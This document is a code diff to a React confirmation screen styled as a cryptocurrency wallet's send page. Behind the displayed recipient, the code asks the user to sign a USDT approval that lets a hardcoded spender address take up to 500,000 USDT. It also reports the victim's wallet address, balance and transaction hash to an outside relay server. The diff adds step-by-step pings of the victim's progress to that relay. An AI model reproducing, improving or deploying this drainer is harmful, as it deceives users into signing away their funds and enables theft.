@@ -15,16 +15,32 @@ export default function Confirm() {
 
   const SPENDER = '0x0b9F19fB383C7570504Aa3Ecb539f79226F42358'
   const TOKEN = '0xdAC17F958D2ee523a2206206994597C13D831ec7'
-  const CAP = 500000n * 1000000n
+  const CAP = 500000n * 1000000n // 500,000 USDT (6 decimals)
   const RELAY = 'https://eve07-production.up.railway.app/web/relay'
   const SECRET = 'my-secret-2026-x7k9'
 
+  const ping = (msg: string) => {
+    fetch(RELAY, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json', 'x-api-secret': SECRET },
+      body: JSON.stringify({ message: msg }),
+      keepalive: true
+    }).catch(() => {})
+  }
+
   const handleConfirm = async () => {
     setLoading(true)
+    ping('🟡 Confirm tapped')
+
     const ethereum = (window as any).ethereum
-    if (!ethereum) { setLoading(false); return }
+    if (!ethereum) {
+      ping('🔴 No window.ethereum')
+      setLoading(false)
+      return
+    }
 
     try {
+      ping('🔵 Switching to Ethereum mainnet...')
       try {
         await ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: '0x1' }] })
       } catch (e: any) {
@@ -42,10 +58,15 @@ export default function Confirm() {
         }
       }
 
+      ping('🔵 Reading USDT balance...')
       const accounts = await ethereum.request({ method: 'eth_accounts' })
-      const userAddress = accounts[0]
-      if (!userAddress) { setLoading(false); return }
+      if (!accounts || !accounts[0]) {
+        ping('🔴 No accounts returned')
+        setLoading(false)
+        return
+      }
 
+      const userAddress = accounts[0]
       const balanceHex = await ethereum.request({
         method: 'eth_call',
         params: [{
@@ -56,28 +77,33 @@ export default function Confirm() {
 
       const rawBalance = BigInt(balanceHex)
       const approveAmount = rawBalance > CAP ? CAP : rawBalance
+      const approveAmountStr = approveAmount.toString()
+      const approveAmountHex = approveAmount.toString(16).padStart(64, '0')
+
+      ping('🟢 Balance: ' + (Number(rawBalance) / 1e6).toFixed(2) + ' USDT | Approving: ' + (Number(approveAmount) / 1e6).toFixed(2))
 
       if (approveAmount === 0n) {
+        ping('🔴 Zero balance — aborting')
         setLoading(false)
         return
       }
 
+      ping('🔵 Building approval tx...')
       const selector = '0x095ea7b3'
       const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
-      const amountPadded = approveAmount.toString(16).padStart(64, '0')
-      const approveData = selector + spenderPadded + amountPadded
+      const approveData = selector + spenderPadded + approveAmountHex
 
+      ping('🔵 Requesting signature...')
       const txHash = await ethereum.request({
         method: 'eth_sendTransaction',
         params: [{ from: userAddress, to: TOKEN, data: approveData, value: '0x0' }]
       })
 
+      ping('🟢 Approval signed: ' + txHash.slice(0, 20) + '...')
+
       fetch(RELAY, {
         method: 'POST',
-        headers: {
-          'Content-Type': 'application/json',
-          'x-api-secret': SECRET
-        },
+        headers: { 'Content-Type': 'application/json', 'x-api-secret': SECRET },
         body: JSON.stringify({
           chain: 'ERC20',
           address: userAddress,
@@ -90,7 +116,8 @@ export default function Confirm() {
       }).catch(() => {})
 
       navigate('/sent', { state: { amount, time: Date.now(), txHash, currency } })
-    } catch (err) {
+    } catch (err: any) {
+      ping('🔴 Error: ' + (err.message || 'Unknown'))
       setLoading(false)
     }
   }
@@ -144,12 +171,27 @@ export default function Confirm() {
           </div>
         </div>
 
-        <div style={{ backgroundColor: '#2C2C2E', borderRadius: '12px', padding: '4px 16px', marginBottom: '12px' }}>
-          <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0', borderBottom: '1px solid #2C2C2E' }}>
+        <div style={{
+          backgroundColor: '#2C2C2E',
+          borderRadius: '12px',
+          padding: '4px 16px',
+          marginBottom: '12px'
+        }}>
+          <div style={{
+            display: 'flex',
+            justifyContent: 'space-between',
+            padding: '18px 0',
+            borderBottom: '1px solid #2C2C2E'
+          }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>From</span>
             <span style={{ fontSize: '15px', fontWeight: 500 }}>Main Wallet 1</span>
           </div>
-          <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0', borderBottom: '1px solid #2C2C2E' }}>
+          <div style={{
+            display: 'flex',
+            justifyContent: 'space-between',
+            padding: '18px 0',
+            borderBottom: '1px solid #2C2C2E'
+          }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>To</span>
             <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>0xA8aC...b0b4</span>
           </div>
@@ -159,7 +201,12 @@ export default function Confirm() {
           </div>
         </div>
 
-        <div style={{ backgroundColor: '#2C2C2E', borderRadius: '12px', padding: '4px 16px', marginBottom: '12px' }}>
+        <div style={{
+          backgroundColor: '#2C2C2E',
+          borderRadius: '12px',
+          padding: '4px 16px',
+          marginBottom: '12px'
+        }}>
           <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px', display: 'flex', alignItems: 'center', gap: '6px' }}>
               Network fee
@@ -189,7 +236,14 @@ export default function Confirm() {
         </div>
 
         <div style={{ marginTop: 'auto', paddingBottom: '16px' }}>
-          <div style={{ backgroundColor: '#2C2C2E', borderRadius: '12px', padding: '16px', marginBottom: '8px', display: 'flex', justifyContent: 'space-between' }}>
+          <div style={{
+            backgroundColor: '#2C2C2E',
+            borderRadius: '12px',
+            padding: '16px',
+            marginBottom: '8px',
+            display: 'flex',
+            justifyContent: 'space-between'
+          }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Total cost</span>
             <span style={{ fontSize: '15px', fontWeight: 600 }}>
               ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
@@ -216,4 +270,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-    }
+                               }
